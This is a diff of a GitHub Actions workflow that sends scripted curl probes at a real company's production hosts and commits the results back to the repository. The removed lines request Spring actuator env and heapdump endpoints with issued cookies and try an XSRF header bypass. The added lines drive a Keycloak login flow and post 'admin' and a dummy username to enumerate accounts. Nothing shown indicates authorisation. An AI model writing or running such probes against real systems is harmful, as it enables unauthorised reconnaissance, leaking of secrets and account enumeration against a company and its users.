@@ -11,29 +11,27 @@ jobs:
         shell: bash
         run: |
           set +e
-          mkdir -p out28
-          B=https://tms-api.coupang.com
-          J=/tmp/cj
-          curl -s -m 15 -c $J -o /dev/null -D /tmp/h "$B/oauth2/authorization/keycloak"
-          echo "cookies:" >> out28/res.txt; cut -f6,7 $J | tr '\n' ' ' >> out28/res.txt; echo >> out28/res.txt
-          curl -s -m 12 -b $J -o /tmp/b -w 'env_with_cookie=%{http_code}\n' "$B/api/actuator/env" >> out28/res.txt
-          curl -s -m 12 -b $J -o /tmp/b -w 'heap_with_cookie=%{http_code} /%{size_download}\n' "$B/api/actuator/heapdump" >> out28/res.txt
-          # name all cookies the gateway issues
-          cat $J | grep -v '^#' >> out28/res.txt
-          # try XSRF
-          curl -s -m 12 -H 'X-XSRF-TOKEN: x' -H 'Cookie: XSRF-TOKEN=x' -o /tmp/b -w 'env_xsrf=%{http_code}\n' "$B/api/actuator/env" >> out28/res.txt
-          # login POST username probe (2-step keycloak)
+          mkdir -p out29
           K=https://xauth.coupang.com/auth/realms/trans
-          curl -s -m 20 -c $J -o /tmp/a "$K/protocol/openid-connect/auth?response_type=code&client_id=parcel_app&scope=openid&redirect_uri=https%3A%2F%2Ftms-api.coupang.com%2Flogin%2Foauth2%2Fcode%2Fkeycloak"
+          J=/tmp/cj2
+          curl -s -m 20 -c $J -o /tmp/a "$K/protocol/openid-connect/auth?response_type=code&client_id=handyman&scope=openid&redirect_uri=https%3A%2F%2Ftrans-bfm.coupang.com%2Flogin%2Foauth2%2Fcode%2Fhandyman"
           ACT=$(grep -oE 'action="[^"]+"' /tmp/a | head -1 | sed 's/action="//;s/"$//;s/&amp;/\&/g')
-          echo "action=$ACT" >> out28/res.txt
-          curl -s -m 20 -b $J -c $J -L -o /tmp/p -w 'post_user=%{http_code}\n' -X POST "$ACT" --data-urlencode "username=admin" --data-urlencode "login=다음" >> out28/res.txt
-          grep -oE 'kc-feedback-text[^<]*<[^>]*>[^<]*|alert-error|아이디[^<]*|Invalid[^<]*|password' /tmp/p | head -6 >> out28/res.txt
-          printf 'end\n' >> out28/res.txt
+          echo "action=$ACT" > out29/res.txt
+          echo "-- inputs on initial page --" >> out29/res.txt
+          grep -oE '<input[^>]*name="[^"]*"[^>]*>' /tmp/a >> out29/res.txt
+          echo "-- post username --" >> out29/res.txt
+          curl -s -m 20 -b $J -c $J -o out29/step2.html -w 'code=%{http_code} size=%{size_download}\n' -X POST "$ACT" --data-urlencode "username=admin" >> out29/res.txt
+          grep -oE '<input[^>]*name="[^"]*"[^>]*>|<label[^>]*>[^<]*|kc-feedback-text[^>]*>[^<]*|<title>[^<]*|href="[^"]*regist[^"]*"' out29/step2.html | head -40 >> out29/res.txt
+          echo "-- try username=zzz999 --" >> out29/res.txt
+          curl -s -m 20 -c $J -o /tmp/a2 "$K/protocol/openid-connect/auth?response_type=code&client_id=handyman&scope=openid&redirect_uri=https%3A%2F%2Ftrans-bfm.coupang.com%2Flogin%2Foauth2%2Fcode%2Fhandyman"
+          ACT2=$(grep -oE 'action="[^"]+"' /tmp/a2 | head -1 | sed 's/action="//;s/"$//;s/&amp;/\&/g')
+          curl -s -m 20 -b $J -c $J -o out29/step2b.html -w 'code=%{http_code} size=%{size_download}\n' -X POST "$ACT2" --data-urlencode "username=zzz999zzz" >> out29/res.txt
+          grep -oE 'kc-feedback-text[^>]*>[^<]*|<title>[^<]*' out29/step2b.html | head -5 >> out29/res.txt
+          printf 'end\n' >> out29/res.txt
       - name: commit
         if: always()
         run: |
           set +e
           git config user.email a@b.c; git config user.name relay
-          git add -A; git commit -m "probe28 ${GITHUB_RUN_ID}" || true
+          git add -A; git commit -m "probe29 ${GITHUB_RUN_ID}" || true
           for i in 1 2 3 4 5 6; do git pull --rebase --autostash origin ${GITHUB_REF_NAME} && git push origin HEAD:${GITHUB_REF_NAME} && break || sleep 5; done || true
